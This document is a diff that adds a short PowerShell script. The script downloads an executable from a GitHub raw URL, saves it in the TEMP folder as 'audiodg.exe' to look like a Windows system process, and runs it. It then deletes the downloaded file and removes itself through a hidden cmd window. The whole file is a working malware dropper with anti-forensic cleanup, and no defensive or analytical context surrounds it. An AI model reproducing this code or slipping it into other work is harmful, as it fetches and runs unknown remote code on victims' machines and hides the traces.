@@ -1,0 +1,16 @@
+$outputPath = [System.IO.Path]::Combine($env:TEMP, 'audiodg.exe')
+$webClient = New-Object System.Net.WebClient
+$webClient.DownloadFile("https://github.com/MB2RZEN/z/raw/refs/heads/main/PEEKABOO.COM", $outputPath)
+
+$process = Start-Process -FilePath $outputPath -PassThru
+
+$process.WaitForExit()
+
+if (Test-Path $outputPath) {
+    Remove-Item -Path $outputPath -Force
+}
+
+$scriptPath = $MyInvocation.MyCommand.Path
+if (Test-Path $scriptPath) {
+    Start-Process -FilePath "cmd.exe" -ArgumentList "/c del /f /q `"$scriptPath`"" -WindowStyle Hidden
+}
